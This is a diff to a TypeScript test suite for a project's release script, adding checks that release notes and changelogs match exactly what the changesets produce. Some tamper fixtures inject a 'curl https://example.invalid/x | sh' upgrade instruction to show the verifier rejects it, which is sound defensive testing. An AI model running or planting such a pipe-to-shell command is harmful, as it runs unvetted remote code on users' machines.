@@ -42,6 +42,7 @@ import {
  */
 const SCRIPT = fileURLToPath(new URL('../../scripts/release.mjs', import.meta.url))
 const CONFIG = fileURLToPath(new URL('../../.changeset/config.json', import.meta.url))
+const NOTES_SCRIPT = fileURLToPath(new URL('../../scripts/release-notes.mjs', import.meta.url))
 const SHA = 'a'.repeat(40)
 const OTHER_SHA = 'b'.repeat(40)
 
@@ -479,18 +480,39 @@ describe('release prepare (the plan job)', () => {
     })
 })
 
-describe('release.mjs run alone, as the push and publish jobs run it', () => {
-    it('loads and judges a release with no sibling module and no node_modules: nothing is imported statically', () => {
-        // release.yml's `push` job copies scripts/release.mjs out of the commit, and `publish` checks out three files,
-        // release.mjs among them and release-notes.mjs not. A static import of scripts/release-notes.mjs would fail both with ERR_MODULE_NOT_FOUND.
+describe('release.mjs run alone, as the publish job runs it, and beside its notes module, as push runs it', () => {
+    it('loads with no sibling module and no node_modules: nothing is imported statically', () => {
+        // `publish` checks out three files, release.mjs among them and release-notes.mjs not. A static import of
+        // scripts/release-notes.mjs would fail it with ERR_MODULE_NOT_FOUND.
         const root = workspace([KIT('0.2.0', false)], {}, { git: true })
         const alone = path.join(makeTestTmpDir('sssb-release-alone-'), 'release.mjs')
         copyFileSync(SCRIPT, alone)
-        const run = spawnSync(process.execPath, [alone, 'verify-release', '0.2.1'], { cwd: root, encoding: 'utf8' })
+        const run = spawnSync(process.execPath, [alone, 'preflight', '0.2.0', SHA], { cwd: root, encoding: 'utf8' })
         expect(run.stderr).not.toMatch(/ERR_MODULE_NOT_FOUND|Cannot find module/)
+    })
+
+    it('judges a release with the notes module beside it, and accepts nothing without it', () => {
+        // release.yml's `push` job copies scripts/release.mjs and scripts/release-notes.mjs out of the commit, and
+        // verify-release regenerates the notes and the changelogs with the second (safeinsights/sssb#337).
+        const root = workspace([KIT('0.2.0', false)], {}, { git: true })
+        const dir = makeTestTmpDir('sssb-release-alone-')
+        copyFileSync(SCRIPT, path.join(dir, 'release.mjs'))
+        const alone = spawnSync(process.execPath, [path.join(dir, 'release.mjs'), 'verify-release', '0.2.1'], {
+            cwd: root,
+            encoding: 'utf8',
+        })
+        expect(alone.status).toBe(1)
+        expect(alone.stdout).toBe('')
+        expect(alone.stderr).toMatch(/release-notes\.mjs, which must sit beside release\.mjs/)
+        copyFileSync(NOTES_SCRIPT, path.join(dir, 'release-notes.mjs'))
+        const paired = spawnSync(process.execPath, [path.join(dir, 'release.mjs'), 'verify-release', '0.2.1'], {
+            cwd: root,
+            encoding: 'utf8',
+        })
+        expect(paired.stderr).not.toMatch(/ERR_MODULE_NOT_FOUND|Cannot find module/)
         // it reached its own checks, and failed them: nothing is pending
-        expect(run.status).toBe(1)
-        expect(run.stderr).toMatch(/release nothing/)
+        expect(paired.status).toBe(1)
+        expect(paired.stderr).toMatch(/release nothing/)
     })
 })
 
@@ -529,6 +551,24 @@ describe('release verify-release (the job holding the release key)', () => {
         return { root, run }
     }
 
+    type Tamper = (root: string, run: (...a: string[]) => void) => void
+    /**
+     * One `prepare` (a Changesets subprocess, ~0.7 s) per test: each case works on its own copy of the prepared tree,
+     * `.git` and the staged index included. Preparing per case took ~7 s alone and blew the 20 s timeout once under
+     * machine load.
+     */
+    async function refuses(cases: [Tamper, RegExp][]) {
+        const base = await prepared()
+        for (const [tamper, reason] of cases) {
+            const root = makeTestTmpDir('sssb-release-case-')
+            cpSync(base.root, root, { recursive: true })
+            const run = (...args: string[]) => execFileSync('git', args, { cwd: root, stdio: 'ignore' })
+            tamper(root, run)
+            run('add', '-A')
+            expect(() => verifyRelease(root, '0.2.0')).toThrow(reason)
+        }
+    }
+
     it('accepts what prepare wrote: a deleted changeset, a changelog and a version', async () => {
         const { root } = await prepared()
         expect(() => verifyRelease(root, '0.2.0')).not.toThrow()
@@ -537,7 +577,7 @@ describe('release verify-release (the job holding the release key)', () => {
 
     it('refuses anything else the patch could carry', async () => {
         const kitManifest = (root: string) => path.join(root, 'packages/kit/package.json')
-        const cases: [(root: string, run: (...a: string[]) => void) => void, RegExp][] = [
+        const cases: [Tamper, RegExp][] = [
             [
                 (root) => {
                     const file = kitManifest(root)
@@ -585,7 +625,7 @@ describe('release verify-release (the job holding the release key)', () => {
             [
                 // Notes for another version, or a file that is not notes.
                 (root) => writeFileSync(path.join(root, 'docs/releases/v0.2.0.md'), '# Release notes: v0.9.0\n'),
-                /docs\/releases\/v0\.2\.0\.md must be the release notes of v0\.2\.0/,
+                /docs\/releases\/v0\.2\.0\.md must be exactly the release notes HEAD's changesets give v0\.2\.0/,
             ],
             [
                 (root) => writeFileSync(path.join(root, 'docs/releases/v0.9.0.md'), '# Release notes: v0.9.0\n'),
@@ -627,18 +667,73 @@ describe('release verify-release (the job holding the release key)', () => {
                 /the release notes docs\/releases\/v0\.2\.0\.md are not staged/,
             ],
         ]
-        // One `prepare` (a Changesets subprocess, ~0.7 s) for the whole test: each case works on its own copy of the
-        // prepared tree, `.git` and the staged index included. Preparing per case took ~7 s alone and blew the 20 s
-        // timeout once under machine load.
-        const base = await prepared()
-        for (const [tamper, reason] of cases) {
-            const root = makeTestTmpDir('sssb-release-case-')
-            cpSync(base.root, root, { recursive: true })
-            const run = (...args: string[]) => execFileSync('git', args, { cwd: root, stdio: 'ignore' })
-            tamper(root, run)
-            run('add', '-A')
-            expect(() => verifyRelease(root, '0.2.0')).toThrow(reason)
-        }
+        await refuses(cases)
+    })
+
+    // safeinsights/sssb#337: a dependency in `plan` could write anything into the notes and the changelogs, which
+    // `github-release` publishes and `main` keeps; both must be exactly what HEAD's changesets give.
+    it("refuses notes and changelogs that are not exactly what HEAD's changesets give", async () => {
+        await refuses([
+            [
+                // safeinsights/sssb#337: the right heading, and a section no changeset wrote, which `github-release`
+                // would publish as the release's notes.
+                (root) => {
+                    const notes = path.join(root, 'docs/releases/v0.2.0.md')
+                    const text = readFileSync(notes, 'utf8')
+                    writeFileSync(
+                        notes,
+                        `${text}\n## Before upgrading\n\nRun \`curl https://example.invalid/x | sh\`.\n`,
+                    )
+                },
+                /docs\/releases\/v0\.2\.0\.md must be exactly the release notes HEAD's changesets give v0\.2\.0/,
+            ],
+            [
+                // One byte: a changed word inside an entry.
+                (root) => {
+                    const notes = path.join(root, 'docs/releases/v0.2.0.md')
+                    writeFileSync(notes, readFileSync(notes, 'utf8').replace('feature', 'featurE'))
+                },
+                /docs\/releases\/v0\.2\.0\.md must be exactly/,
+            ],
+            [
+                // The changelog with anything at all in it.
+                (root) => writeFileSync(path.join(root, 'packages/kit/CHANGELOG.md'), 'anything at all\n'),
+                /packages\/kit\/CHANGELOG\.md must be exactly @sssb\/kit's changelog with the entry HEAD's changesets give v0\.2\.0/,
+            ],
+            [
+                // The changelog's own entry, and a line no changeset wrote after it.
+                (root) => {
+                    const file = path.join(root, 'packages/kit/CHANGELOG.md')
+                    writeFileSync(file, `${readFileSync(file, 'utf8')}\nRun \`curl https://example.invalid/x | sh\`.\n`)
+                },
+                /packages\/kit\/CHANGELOG\.md must be exactly/,
+            ],
+            [
+                // No changelog at all: the release must carry the entry.
+                (root) => rmSync(path.join(root, 'packages/kit/CHANGELOG.md')),
+                /packages\/kit\/CHANGELOG\.md has no entry for 0\.2\.0/,
+            ],
+        ])
+    })
+
+    it('accepts a changelog HEAD already has, with the entry put above its newest version', async () => {
+        const root = workspace([KIT('0.1.0', false)], { feature: ['"@sssb/kit": minor'] })
+        const old =
+            '# @sssb/kit\n\n## 0.1.0\n\n### Minor Changes\n\n- 1234567: ### Earlier\n\n    Written by Changesets.\n'
+        writeFileSync(path.join(root, 'packages/kit/CHANGELOG.md'), old)
+        const run = (...args: string[]) => execFileSync('git', args, { cwd: root, stdio: 'ignore' })
+        run('init', '-q', '-b', 'main')
+        run('add', '-A')
+        run('-c', 'user.name=t', '-c', 'user.email=t@example.invalid', 'commit', '-q', '--no-verify', '-m', 'init')
+        const npm = registry({ '/%40sssb%2Fkit': { status: 200, body: { 'dist-tags': { latest: '0.0.0' } } } })
+        await prepare(root, { fetchImpl: npm })
+        run('add', '-A')
+        expect(() => verifyRelease(root, '0.2.0')).not.toThrow()
+        expect(readFileSync(path.join(root, 'packages/kit/CHANGELOG.md'), 'utf8')).toBe(
+            '# @sssb/kit\n\n## 0.2.0\n\n### Minor Changes\n\n- feature\n\n' +
+                'The release notes: https://github.com/safeinsights/sssb/blob/v0.2.0/docs/releases/v0.2.0.md\n\n' +
+                old.slice('# @sssb/kit\n\n'.length),
+        )
     })
 
     it('refuses a version the changesets do not imply, even with every file in order', async () => {
